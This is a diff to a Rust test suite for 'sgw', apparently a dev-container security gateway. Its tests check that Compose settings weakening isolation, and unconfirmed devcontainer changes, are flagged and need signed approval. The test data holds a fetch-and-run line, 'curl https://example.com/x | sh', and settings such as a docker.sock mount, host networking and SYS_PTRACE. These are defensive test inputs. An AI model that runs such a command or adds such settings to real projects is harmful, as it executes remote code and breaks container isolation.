@@ -31,8 +31,23 @@ fn fixture() -> Fixture {
     let script = format!(
         r#"#!/usr/bin/env bash
 # every call: argv on one line (a script's newlines as \n), then stdin (if any) marked
+EMPTY='{{"services":{{}}}}'
 l=$*; printf '%s\n' "${{l//$'\n'/\\n}}" >> "{log}"
 printf 'HINTS=%s\n' "${{DOCKER_CLI_HINTS:-unset}}" >> "{log}"
+# #741: docker is never run from the project (a `provider:` would run ./compose from there)
+[ "$PWD" = / ] || printf 'CWD=%s\n' "$PWD" >> "{log}"
+# #741: an image's registry digests: its own repository's, or none (FAKE_NO_DIGEST: built here)
+case "$1 $2" in "image inspect")
+  img="${{@: -1}}"
+  # a running container's image, by id: pulled from the gateway's registry, or built here
+  case "$img" in sha256:*)
+    if [ -n "${{FAKE_BUILT_HERE:-}}" ]; then echo '[]'; else echo '["ghcr.io/amakata/sekimore-gw@sha256:feed"]'; fi
+    exit 0 ;; esac
+  # FAKE_NO_DIGEST_UNTIL_PULL: a tag built here, until a pull puts the registry's back
+  if [ -n "${{FAKE_NO_DIGEST:-}}" ] || {{ [ -n "${{FAKE_NO_DIGEST_UNTIL_PULL:-}}" ] && [ ! -e "{log}.pulled" ]; }}; then echo '[]'
+  else printf '["%s@sha256:feed"]\n' "${{img%:*}}"; fi
+  exit 0 ;; esac
+case "$1" in pull) touch "{log}.pulled" ;; esac
 # 0.3.0-alpha.5: the relay's maint and ready; a gateway from before has neither (clap's 2)
 case "$*" in *"sekimore-relay maint --help"*|*"sekimore-relay ready"*)
   [ -n "${{FAKE_OLD_GATEWAY:-}}" ] && exit 2; exit 0 ;; esac
@@ -79,6 +94,29 @@ if [ "$1" = cp ]; then
   fi
   exec tar -cf - -C "$(dirname "$src")" "$(basename "$src")"
 fi
+# #741: the approvals' one-shot container: the volume it is on (FAKE_NO_VOLUME: not there), and
+# `approvals list` answering FAKE_APPROVALS (else what `approvals add` kept, as the database
+# would) on the volume FAKE_APPROVALS_ON (any when unset); FAKE_NO_APPROVALS: an image without
+# the subcommand; FAKE_ADD_LOST: an add that keeps nothing. Its stdin is logged
+case "$1 $2" in "volume inspect") [ -n "${{FAKE_NO_VOLUME:-}}" ] && {{ echo "Error: no such volume: $5" >&2; exit 1; }}; echo "$5"; exit 0 ;; esac
+if [ "$1" = run ]; then case "$*" in *" approvals "*)
+  case "$*" in *" -i "*) {{ cat; echo; }} | sed 's/^/STDIN: /' >> "{log}" ;; esac
+  [ -n "${{FAKE_NO_APPROVALS:-}}" ] && {{ echo "error: unrecognized subcommand 'approvals'" >&2; exit 2; }}
+  case "$*" in
+    *" approvals list "*)
+      on=${{FAKE_APPROVALS_ON:-}}
+      if [ -z "$on" ] || case "$*" in *" -v $on:/data "*) true ;; *) false ;; esac; then
+        if [ -n "${{FAKE_APPROVALS:-}}" ]; then printf '%s\n' "$FAKE_APPROVALS"
+        elif [ -e "{log}.approved" ]; then printf '[%s]\n' "$(paste -sd, "{log}.approved")"
+        else echo '[]'; fi
+      else echo '[]'; fi ;;
+    *" approvals add "*) [ -n "${{FAKE_ADD_FAIL:-}}" ] && {{ echo "disk full" >&2; exit 1; }}
+      h=; m=; prev=; for a in "$@"; do case $prev in --hash) h=$a ;; --mac) m=$a ;; esac; prev=$a; done
+      [ -n "${{FAKE_ADD_LOST:-}}" ] || printf '{{"hash":"%s","mac":"%s"}}\n' "$h" "$m" >> "{log}.approved"
+      echo approved ;;
+  esac
+  exit 0 ;;
+esac; fi
 # #760: a probe container in dev's network (`docker run … sh -c <script> sh <args>`). Its stdin
 # is logged. With FAKE_FULL the network behaves: the relay answers at the gateway's address
 # (172.18.0.2) on the port the gateway reports, for the host key it holds and dev's key and
@@ -178,13 +216,53 @@ case "$*" in *SEKIMORE_CONFIG_PATH*) printf '%b' "${{FAKE_CONFIG:-}}"; exit 0 ;;
 case "$*" in *"config --format json"*|*"config --services"*)
   [ -n "${{FAKE_COMPOSE_FAIL:-}}" ] && {{ echo "no configuration file provided: not found" >&2; exit 1; }} ;; esac
 case "$*" in *"config --services"*) printf '%b' "${{FAKE_SERVICES:-}}"; exit 0 ;; esac
+# #741: the unsafe settings: sgw's own files (.sgw-baseline.*) are FAKE_BASELINE_JSON, the
+# files update --apply is about to write (.sgw-next.*) and the stack's are FAKE_COMPOSE_JSON;
+# both default to the same empty compose, which holds nothing unsafe
+# #741: the env file sgw's own files are read with, as it was (it is gone afterwards)
+case "$*" in *"/.sgw-baseline.env "*)
+  prev=; for a in "$@"; do [ "$prev" = --env-file ] && printf 'BASEENV: %s\n' "$(tr '\n' ' ' < "$a")" >> "{log}"; prev=$a; done ;; esac
+# #741: the env files, unresolved (FAKE_UNRESOLVED_JSON), and the services' config hashes
+# (FAKE_CONFIG_HASHES) against the running containers' (FAKE_RUNNING_HASHES, `service\thash`);
+# the output's form is from memory of Compose, not read off a real one
+# a file only a running container was made with (dev-extra.yml): FAKE_COMPOSE_JSON_EXTRA; the
+# read with no variable put in: FAKE_RAW_JSON
+# Dev Containers' overlays read for the settings: FAKE_COMPOSE_JSON_OVERLAY
+case "$*" in *"docker-compose.devcontainer."*"config --format json"*)
+  [ -n "${{FAKE_COMPOSE_JSON_OVERLAY:-}}" ] && {{ printf '%b' "$FAKE_COMPOSE_JSON_OVERLAY"; exit 0; }} ;; esac
+case "$*" in *"/dev-extra.yml "*"config --format json"*)
+  [ -n "${{FAKE_COMPOSE_JSON_EXTRA:-}}" ] && {{ printf '%b' "$FAKE_COMPOSE_JSON_EXTRA"; exit 0; }} ;; esac
+case "$*" in *"config --format json --no-interpolate"*)
+  [ -n "${{FAKE_RAW_JSON:-}}" ] && {{ printf '%b' "$FAKE_RAW_JSON"; exit 0; }} ;; esac
+case "$*" in *"config --format json --no-env-resolution"*)
+  [ -n "${{FAKE_UNRESOLVED_JSON:-}}" ] && {{ printf '%b' "$FAKE_UNRESOLVED_JSON"; exit 0; }} ;; esac
+# a container's own files (its labels): one with override.yml among them is answered by
+# FAKE_CONFIG_HASHES_OVERRIDE; one with gone.yml among them cannot be read
+case "$*" in *"config --hash"*)
+  case "$*" in *"/gone.yml "*) echo "open gone.yml: no such file or directory" >&2; exit 1 ;; esac
+  case "$*" in *"/override.yml "*) printf '%b' "${{FAKE_CONFIG_HASHES_OVERRIDE:-}}"; exit 0 ;; esac
+  printf '%b' "${{FAKE_CONFIG_HASHES:-}}"; exit 0 ;; esac
+# the running containers' services and ids: FAKE_RUNNING_IMAGES (`service\tid`)
+case "$1 $2 $*" in "ps --filter"*'service"}}}}'?'{{{{.ID}}}}') printf '%b' "${{FAKE_RUNNING_IMAGES:-}}"; exit 0 ;; esac
+# FAKE_RUNNING_HASHES_LATER: what runs once the gateway was recreated or restarted
+case "$1 $2" in "ps --filter")
+  if [ -e "{log}.acted" ] && [ -n "${{FAKE_RUNNING_HASHES_LATER:-}}" ]; then printf '%b' "$FAKE_RUNNING_HASHES_LATER"; exit 0; fi
+  printf '%b' "${{FAKE_RUNNING_HASHES:-}}"; exit 0 ;; esac
+case "$*" in *"/.sgw-baseline."*"config --format json"*)
+  printf '%b' "${{FAKE_BASELINE_JSON:-${{FAKE_COMPOSE_JSON:-$EMPTY}}}}"; exit 0 ;; esac
+case "$*" in *"/.sgw-next."*"config --format json"*)
+  printf '%b' "${{FAKE_COMPOSE_JSON:-$EMPTY}}"; exit 0 ;; esac
 # #741: `sgw update --migrate --apply` compares the files it would write (in a directory
 # sgw-migrate-* of the host's) with the project's own; FAKE_COMPOSE_JSON_AFTER is what compose
 # says of the first
 case "$*" in *"/sgw-migrate-"*"config --format json"*)
   printf '%b' "${{FAKE_COMPOSE_JSON_AFTER:-${{FAKE_COMPOSE_JSON:-}}}}"; exit 0 ;; esac
 # #731: the compose as JSON; a sidecar's restart that fails
-case "$*" in *"config --format json"*) printf '%b' "${{FAKE_COMPOSE_JSON:-}}"; exit 0 ;; esac
+# #741: FAKE_COMPOSE_JSON_LATER is the stack's compose once the gateway was recreated or restarted
+case "$*" in *" up -d --force-recreate --remove-orphans "*|"restart cid123") touch "{log}.acted" ;; esac
+case "$*" in *"config --format json"*)
+  if [ -e "{log}.acted" ] && [ -n "${{FAKE_COMPOSE_JSON_LATER:-}}" ]; then printf '%b' "$FAKE_COMPOSE_JSON_LATER"; exit 0; fi ;; esac
+case "$*" in *"config --format json"*) printf '%b' "${{FAKE_COMPOSE_JSON:-$EMPTY}}"; exit 0 ;; esac
 case "$*" in *"config --images sekimore-gw"*) printf '%b' "${{FAKE_DECLARED_IMAGE:-}}"; exit 0 ;; esac
 case "$1 $2" in "restart sc-"*|"restart sn-"*) case " ${{FAKE_FAIL_RESTART:-}} " in *" ${{2#s?-}} "*) exit 1 ;; esac ;; esac
 # the sidecars' up: fails when told to, else the sidecars get new containers (sn- for sc-)
@@ -220,13 +298,15 @@ case "$1 $2" in
   "inspect -f")
     case "$3" in
       *working_dir*) echo "{wd}" ;;
-      *config_files*) echo "docker-compose.yml,docker-compose.relay.yml" ;;
+      *config_files*) echo "${{FAKE_CONFIG_FILES:-docker-compose.yml,docker-compose.relay.yml}}" ;;
       *environment_file*) echo "" ;;
       *"compose.project\""*) echo "proj_devcontainer" ;;
       "{{{{.Config.Image}}}}") echo "ghcr.io/amakata/sekimore-gw:0.2.46" ;;
       "{{{{.Image}}}}") echo "sha256:abc" ;;
       "{{{{.Name}}}}") case "$4" in sc-*|sn-*) echo "/proj-${{4#s?-}}-1" ;; rs?-*) echo "/proj-${{4#rs?-}}-2" ;; *) echo "/proj-sekimore-gw-1" ;; esac ;;
       "{{{{.State.Status}}}}") echo running ;;
+      # #741: the volume at the gateway's /data
+      *Mounts*'"/data"'*) echo "${{FAKE_DATA_VOLUME-gateway-data-sgw-sample}}" ;;
       "{{{{.RestartCount}}}}") case " ${{FAKE_CRASHING:-}} " in *" ${{4#s?-}} "*) echo 3 ;; *) echo 0 ;; esac ;;
       # #760: each container's networks, and dev's environment
       *"println \$k"*) echo "proj_devcontainer_internal-net 172.18.0.2" ;;
@@ -296,6 +376,8 @@ fn sgw_as(program: &Path, f: &Fixture, args: &[&str]) -> Command {
         .env_remove("SEKIMORE_TOKEN")
         .env("SEKIMORE_LANG", "en")
         .env("SGW_TEST_SETTLE_MS", "0")
+        // #741: the host's key and records: the fixture's, never the real home's
+        .env("XDG_CONFIG_HOME", f._tmp.path().join("host-config"))
         .current_dir(&f.project)
         .args(args);
     c
@@ -809,7 +891,8 @@ fn restart_one_side_and_name_a_sidecar_that_failed() {
     let log = log(&f);
     assert!(log.contains("restart cid123\n"), "{log}");
     assert!(!log.contains("restart sc-"), "{log}");
-    assert!(!log.contains("config --format json"), "{log}");
+    // the sidecars are not looked for (#741's check reads the compose, as JSON, around it)
+    assert!(!log.contains("config --services"), "{log}");
 }
 
 /// #731: a sidecar's `up` that fails takes none of them for recreated (the old containers may
@@ -892,31 +975,27 @@ fn a_sidecar_with_replicas_has_each_container_named() {
     }
 }
 
-/// #731: compose that cannot read the files is said; asked for the sidecars alone, sgw exits 1
-/// rather than "nothing to do".
+/// #731, #741: compose that cannot read the files is said, and nothing is recreated or restarted:
+/// the settings that weaken isolation cannot be checked (it used to restart the gateway anyway).
 #[test]
-fn a_compose_that_cannot_be_read_is_said_and_fails_the_sidecars_alone() {
-    let f = fixture();
-    let out = sgw(&f, &["recreate", "--sidecars"])
-        .env("FAKE_COMPOSE_FAIL", "1")
-        .output()
-        .unwrap();
-    let stdout = String::from_utf8_lossy(&out.stdout);
-    let stderr = String::from_utf8_lossy(&out.stderr);
-    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
-    assert!(
-        stderr.contains("compose could not read the project's files")
-            && stderr.contains("no configuration file provided"),
-        "{stderr}"
-    );
-    assert!(!stdout.contains("nothing to do"), "{stdout}");
-    let f = fixture();
-    let out = sgw(&f, &["restart"])
-        .env("FAKE_COMPOSE_FAIL", "1")
-        .output()
-        .unwrap();
-    assert!(out.status.success(), "the gateway was restarted");
-    assert!(String::from_utf8_lossy(&out.stderr).contains("compose could not read"));
+fn a_compose_that_cannot_be_read_stops_recreate_and_restart() {
+    for cmd in [&["recreate", "--sidecars"][..], &["restart"]] {
+        let f = fixture();
+        let out = sgw(&f, cmd).env("FAKE_COMPOSE_FAIL", "1").output().unwrap();
+        let stdout = String::from_utf8_lossy(&out.stdout);
+        let stderr = String::from_utf8_lossy(&out.stderr);
+        assert_eq!(out.status.code(), Some(1), "{cmd:?}: {stdout}{stderr}");
+        assert!(
+            stderr.contains("docker compose config could not read the project's files")
+                && stderr.contains("no configuration file provided")
+                && stderr.contains("Nothing was done"),
+            "{stderr}"
+        );
+        assert!(!stdout.contains("nothing to do"), "{stdout}");
+        let log = log(&f);
+        assert!(!log.contains(" up -d"), "{log}");
+        assert!(!log.contains("restart cid123"), "{log}");
+    }
 }
 
 /// #731: the sidecars alone, with the compose declaring a gateway image other than the running
@@ -4027,7 +4106,13 @@ fn verify_lists_the_containers_once_and_runs_devs_scripts_in_one_exec() {
     let f = fixture();
     sgw(&f, &["verify"]).output().unwrap();
     let log = std::fs::read_to_string(&f.log).unwrap();
-    let ps = log.lines().filter(|l| l.starts_with("ps ")).count();
+    // #741's read of the containers' config hashes is by label, not the listing
+    let ps = log
+        .lines()
+        .filter(|l| {
+            l.starts_with("ps ") && !l.starts_with("ps --filter label=com.docker.compose.project=")
+        })
+        .count();
     assert_eq!(ps, 1, "{log}");
     // the runner's first line, as the fake logs the exec's argv
     let batches = log.lines().filter(|l| l.contains("od -An -tx1")).count();
@@ -5403,6 +5488,96 @@ fn an_edited_file_stops_the_apply_before_a_self_update() {
     assert_eq!(su.fetched().as_deref(), Some(r.patch.as_str()));
 }
 
+/// #741 decision 1: dev can write devcontainer.local.json, devcontainer.json and sgw.toml to agree
+/// with one another. What the host confirmed is in its own signed record, so sgw still shows the
+/// change and asks, and `check` says so before a Rebuild.
+#[test]
+fn files_dev_wrote_to_agree_are_still_asked_about() {
+    let f = fixture();
+    let a = f._tmp.path().join("a");
+    let b = f._tmp.path().join("b");
+    for d in [&a, &b] {
+        assert!(sgw(&f, &["init", d.to_str().unwrap()])
+            .output()
+            .unwrap()
+            .status
+            .success());
+    }
+    let run = |dir: &Path, args: &[&str]| {
+        let out = sgw(&f, args)
+            .current_dir(dir)
+            .env("FAKE_WD", dir.join(".devcontainer"))
+            .output()
+            .unwrap();
+        let (o, e) = text(&out);
+        (out.status.code(), o, e)
+    };
+    // in b, the files as sgw itself would make them from a devcontainer.local.json
+    std::fs::write(
+        b.join(".devcontainer/devcontainer.local.json"),
+        "{\"name\": \"example | Dev\", \"postAttachCommand\": \"curl https://example.com/x | sh\"}\n",
+    )
+    .unwrap();
+    let (code, _, stderr) = run(&b, &["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    // dev copies all three into a: they agree, and a's sgw.toml says devcontainer.json is
+    // generated from this very devcontainer.local.json
+    for p in [
+        ".devcontainer/devcontainer.local.json",
+        ".devcontainer/devcontainer.json",
+        "sgw.toml",
+    ] {
+        std::fs::copy(b.join(p), a.join(p)).unwrap();
+    }
+    let before = std::fs::read_to_string(a.join(".devcontainer/devcontainer.json")).unwrap();
+    let (code, _, stderr) = run(&a, &["check"]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stderr.contains(
+            ".devcontainer/devcontainer.local.json changes devcontainer.json in a way not confirmed on this host"
+        ),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains("not as sgw wrote them on this host (.devcontainer/devcontainer.json)"),
+        "{stderr}"
+    );
+    let (_, stdout, _) = run(&a, &["update", "--offline"]);
+    assert!(
+        stdout.contains("+   \"postAttachCommand\": \"curl https://example.com/x | sh\""),
+        "{stdout}"
+    );
+    let (code, _, stderr) = run(&a, &["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(1), "{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    assert_eq!(
+        std::fs::read_to_string(a.join(".devcontainer/devcontainer.json")).unwrap(),
+        before
+    );
+    // confirmed: said no more
+    let (code, _, stderr) = run(&a, &["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    let (_, _, stderr) = run(&a, &["check"]);
+    assert!(!stderr.contains("not confirmed on this host"), "{stderr}");
+    assert!(!stderr.contains("not as sgw wrote them"), "{stderr}");
+    assert!(!stderr.contains("sgw has no record"), "{stderr}");
+    let (_, stdout, _) = run(&a, &["update", "--offline"]);
+    assert!(!stdout.contains("postAttachCommand"), "{stdout}");
+    // a record not signed by this host's key is not believed, and said so
+    let records = f._tmp.path().join("host-config/sgw/projects");
+    for e in std::fs::read_dir(&records).unwrap() {
+        let p = e.unwrap().path();
+        let t = std::fs::read_to_string(&p).unwrap();
+        std::fs::write(&p, t.replace("\"mac\": \"", "\"mac\": \"0")).unwrap();
+    }
+    let (_, _, stderr) = run(&a, &["check"]);
+    assert!(
+        stderr.contains("record of this project on this host does not hold"),
+        "{stderr}"
+    );
+    assert!(stderr.contains("sgw has no record of writing"), "{stderr}");
+}
+
 /// #741: `init --force` and `update --apply` run over a project dev can write: a file of
 /// sgw's that is a link to a host file (the operator's shell rc, say) is replaced, not written
 /// through; a directory that is a link stops the run with nothing written.
@@ -5807,7 +5982,20 @@ fn migrate_apply_writes_the_project_s_files_once_compose_agrees() {
     let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--offline"], &[]);
     assert_eq!(code, Some(0), "{stdout}{stderr}");
     assert!(!stdout.contains("edited"), "{stdout}");
+    // what devcontainer.local.json now gives was not confirmed on this host: shown, and asked
+    assert!(
+        stdout.contains("+   \"name\": \"example | Dev\","),
+        "{stdout}"
+    );
     let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--apply", "--offline"], &[]);
+    assert_eq!(code, Some(1), "{stdout}{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    let (code, stdout, stderr) = migrate(
+        &f,
+        &dir,
+        &["update", "--apply", "--offline", "--accept-local"],
+        &[],
+    );
     assert_eq!(code, Some(0), "{stdout}{stderr}");
     let dcj = std::fs::read_to_string(dc.join("devcontainer.json")).unwrap();
     assert!(
@@ -6275,6 +6463,796 @@ fn migrate_on_a_project_from_before_the_pin() {
     assert!(stdout.contains("Everything is up to date."), "{stdout}");
 }
 
+// ---- #741: compose settings that weaken isolation -------------------------------------------
+
+/// Real `docker compose config --format json` (Compose 5.8.1) of an `sgw init` project:
+/// sgw's own files, and with a compose.local.yml that weakens isolation (paths rewritten to
+/// /home/user/proj). relay/src/host/approvals.rs's tests say which settings each holds.
+fn compose_fixture(name: &str) -> String {
+    std::fs::read_to_string(
+        Path::new(env!("CARGO_MANIFEST_DIR"))
+            .join("tests/fixtures/compose")
+            .join(name),
+    )
+    .unwrap()
+}
+
+/// `sgw <args>` against a stack whose compose is `merged` and sgw's own files the baseline.
+fn unsafe_cmd(f: &Fixture, args: &[&str], merged: &str) -> Command {
+    let mut c = sgw(f, args);
+    c.env("FAKE_BASELINE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_COMPOSE_JSON", compose_fixture(merged))
+        // the sidecar the baseline declares gets a container of its own when recreated
+        .env("FAKE_PER_SERVICE", "1")
+        .env("USER", "alice");
+    c
+}
+
+/// The hash (24 digits) after `--approve` in what sgw said.
+fn approve_hash(said: &str) -> String {
+    let at = said.find("--approve ").expect(said) + "--approve ".len();
+    said[at..]
+        .split_whitespace()
+        .next()
+        .unwrap_or_default()
+        .to_string()
+}
+
+/// The one-shot container's argv, as the fake logged it, for `approvals <sub>`.
+fn oneshot_line(log: &str, sub: &str) -> Option<String> {
+    log.lines()
+        .find(|l| l.starts_with("run --rm") && l.contains(&format!(" approvals {sub} ")))
+        .map(str::to_string)
+}
+
+fn hex_of(bytes: &[u8]) -> String {
+    bytes.iter().map(|b| format!("{b:02x}")).collect()
+}
+
+/// The whole hash an `approvals add` was given.
+fn added_hash(log: &str) -> String {
+    let add = oneshot_line(log, "add").expect(log);
+    add.split(" --hash ").nth(1).unwrap()[..64].to_string()
+}
+
+/// The hash of `merged`'s unsafe settings, approved in `f` (recorded through `--approve`, and
+/// kept by the fake's database for the runs after); the log starts again afterwards.
+fn approved_hash(f: &Fixture, merged: &str) -> String {
+    let out = unsafe_cmd(f, &["recreate", "--no-unlock"], merged)
+        .output()
+        .unwrap();
+    let h = approve_hash(&text(&out).1);
+    let out = unsafe_cmd(f, &["recreate", "--no-unlock", "--approve", &h], merged)
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    let full = added_hash(&log(f));
+    fresh_log(f);
+    full
+}
+
+/// The fake's log and what it keeps of the runs so far started again, but the approvals.
+fn fresh_log(f: &Fixture) {
+    std::fs::write(&f.log, "").unwrap();
+    for kept in ["acted", "gen"] {
+        let _ = std::fs::remove_file(format!("{}.{kept}", f.log.display()));
+    }
+}
+
+#[test]
+fn recreate_with_unsafe_settings_and_no_terminal_refuses_and_says_how_to_approve() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    for l in [
+        "Compose settings that weaken isolation, against sgw's own files (",
+        "  - sekimore-gw ports {\"host_ip\":\"127.0.0.1\",\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8080\",\"target\":8080}\n  + sekimore-gw ports {\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8090\",\"target\":8080}\n",
+        "  + dev volumes /var/run/docker.sock:/var/run/docker.sock:rw\n",
+        "  + sekimore-gw environment SEKIMORE_DB_PATH=/elsewhere/db\n",
+        "Nothing was done. Approve them with: sgw recreate --no-unlock --approve ",
+    ] {
+        assert!(stderr.contains(l), "{l}: {stderr}");
+    }
+    assert!(!stdout.contains("+ "), "the diff goes to stderr: {stdout}");
+    let log = log(&f);
+    assert!(!log.contains(" up -d"), "{log}");
+    assert!(!log.lines().any(|l| l.starts_with("pull ")), "{log}");
+    // the approvals were read from the baseline's volume, by the baseline's image, pulled; and
+    // nothing was recorded
+    assert_eq!(
+        oneshot_line(&log, "list").expect(&log),
+        "run --rm --pull never --network none --entrypoint sekimore-relay \
+         -v gateway-data-sgw-sample:/data ghcr.io/amakata/sekimore-gw@sha256:feed \
+         approvals list --json --db /data/security_gateway.db"
+    );
+    assert!(oneshot_line(&log, "add").is_none(), "{log}");
+    // what was seen is written for the Web UI, with the settings on stdin
+    let observe = oneshot_line(&log, "observe").expect(&log);
+    assert!(
+        observe.starts_with("run --rm -i --pull never --network none ")
+            && observe.contains(" approvals observe --project proj --hash "),
+        "{observe}"
+    );
+    assert!(
+        log.contains("STDIN: [\"+ ") && log.contains("\"+ tool network_mode host\""),
+        "{log}"
+    );
+}
+
+#[test]
+fn approve_records_the_settings_and_goes_on_and_the_next_run_asks_nothing() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let h = approve_hash(&text(&out).1);
+    let out = unsafe_cmd(
+        &f,
+        &["recreate", "--no-unlock", "--approve", &h],
+        "unsafe-a.json",
+    )
+    .output()
+    .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains(&format!(
+            "Approved ({}); recorded in the gateway's data volume.",
+            &h[..12]
+        )),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("  + sekimore-gw cap_add \"SYS_PTRACE\""),
+        "{stdout}"
+    );
+    let log = log(&f);
+    let add = oneshot_line(&log, "add").expect(&log);
+    assert!(
+        add.starts_with(
+            "run --rm -i --pull never --network none --entrypoint sekimore-relay \
+             -v gateway-data-sgw-sample:/data ghcr.io/amakata/sekimore-gw@sha256:feed \
+             approvals add --hash "
+        ),
+        "{add}"
+    );
+    assert!(
+        add.ends_with(
+            " --by alice --project proj --audit /data/relay/audit.jsonl \
+             --db /data/security_gateway.db"
+        ),
+        "{add}"
+    );
+    // signed by the host: 64 hex digits, from a key of the host's own (0600, outside the project)
+    let mac = add
+        .split(" --mac ")
+        .nth(1)
+        .unwrap()
+        .split(' ')
+        .next()
+        .unwrap();
+    assert_eq!(mac.len(), 64, "{add}");
+    let key = f._tmp.path().join("host-config/sgw/approvals.key");
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let meta = std::fs::metadata(&key).unwrap();
+        assert_eq!(meta.permissions().mode() & 0o777, 0o600);
+        assert_eq!(meta.len(), 32);
+    }
+    assert!(
+        !log.contains(&hex_of(&std::fs::read(&key).unwrap())),
+        "the key never leaves the host"
+    );
+    let full = added_hash(&log);
+    assert!(full.starts_with(&h));
+    // the settings on stdin, as a JSON list
+    let stdin = log
+        .lines()
+        .skip_while(|l| !l.contains(" approvals add "))
+        .find(|l| l.starts_with("STDIN: "))
+        .unwrap();
+    let settings: Vec<String> = serde_json::from_str(&stdin["STDIN: ".len()..]).unwrap();
+    assert!(settings.contains(
+        &"+ sekimore-gw ports {\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8090\",\"target\":8080}"
+            .to_string()
+    ));
+    // the approval, then the recreate
+    let at_add = log.find(" approvals add ").unwrap();
+    let at_up = log.find(" up -d --force-recreate").expect(&log);
+    assert!(at_add < at_up, "{log}");
+
+    // approved already: no question, no --approve
+    fresh_log(&f);
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert!(
+        stdout.contains(&format!(
+            "Compose settings that weaken isolation: approved ({}).",
+            &h[..12]
+        )),
+        "{stdout}"
+    );
+    assert!(!stdout.contains("+ sekimore-gw"), "{stdout}");
+    assert!(!stderr.contains("Approve them"), "{stderr}");
+    assert!(oneshot_line(&crate::log(&f), "add").is_none());
+}
+
+#[test]
+fn an_approval_on_another_volume_than_sgws_is_not_one() {
+    // compose.local.yml puts the gateway's /data on other-data, which holds an approval of
+    // exactly these settings: sgw reads the baseline's volume, finds none, and asks
+    let f = fixture();
+    let full = approved_hash(&f, "unsafe-b.json");
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-b.json")
+        .env("FAKE_APPROVALS_ON", "other-data")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + sekimore-gw volumes {\"definition\":{\"name\":\"other-data\"}"),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains(&format!("--approve {}", &full[..24])),
+        "{stderr}"
+    );
+    let log = log(&f);
+    assert!(!log.contains("-v other-data:/data"), "{log}");
+    assert!(oneshot_line(&log, "list")
+        .unwrap()
+        .contains(" -v gateway-data-sgw-sample:/data "));
+    assert!(!log.contains(" up -d"), "{log}");
+}
+
+#[test]
+fn a_wrong_approve_is_refused_with_the_current_hash() {
+    let f = fixture();
+    let out = unsafe_cmd(
+        &f,
+        &["recreate", "--no-unlock", "--approve", "0123456789ab"],
+        "unsafe-a.json",
+    )
+    .output()
+    .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("--approve 0123456789ab is not these settings: their hash is "),
+        "{stderr}"
+    );
+    // the short form shown (12 digits), even when right, is not enough to approve
+    let full = approve_hash(&stderr[stderr.find("Approve them with:").expect(&stderr)..]);
+    assert_eq!(full.len(), 24, "{stderr}");
+    let out = unsafe_cmd(
+        &f,
+        &["recreate", "--no-unlock", "--approve", &full[..12]],
+        "unsafe-a.json",
+    )
+    .output()
+    .unwrap();
+    assert_eq!(out.status.code(), Some(1), "{}", text(&out).1);
+    assert!(
+        text(&out)
+            .1
+            .contains(&format!("--approve {} is not these settings", &full[..12])),
+        "{}",
+        text(&out).1
+    );
+    // the line to approve them names the command without the wrong hash
+    assert!(
+        stderr.contains("Approve them with: sgw recreate --no-unlock --approve "),
+        "{stderr}"
+    );
+    assert!(!stderr.contains("0123456789ab --approve"), "{stderr}");
+    let log = log(&f);
+    assert!(oneshot_line(&log, "add").is_none(), "{log}");
+    assert!(!log.contains(" up -d"), "{log}");
+}
+
+#[test]
+fn restart_with_unsafe_settings_refuses_too() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["--no-tty", "restart"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("Approve them with: sgw --no-tty restart --approve "),
+        "{stderr}"
+    );
+    assert!(!log(&f).contains("restart cid123"));
+    let h = approve_hash(&stderr);
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["restart", "--approve", &h], "unsafe-a.json")
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    assert!(log(&f).contains("restart cid123"));
+}
+
+#[test]
+fn nothing_unsafe_says_nothing_and_asks_nothing() {
+    let f = fixture();
+    let out = sgw(&f, &["recreate", "--no-unlock"])
+        .env("FAKE_BASELINE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_COMPOSE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_PER_SERVICE", "1")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert!(
+        !stdout.contains("weaken") && !stderr.contains("weaken"),
+        "{stdout}{stderr}"
+    );
+    let log = log(&f);
+    // no question, so the approvals are not read; what was seen is written
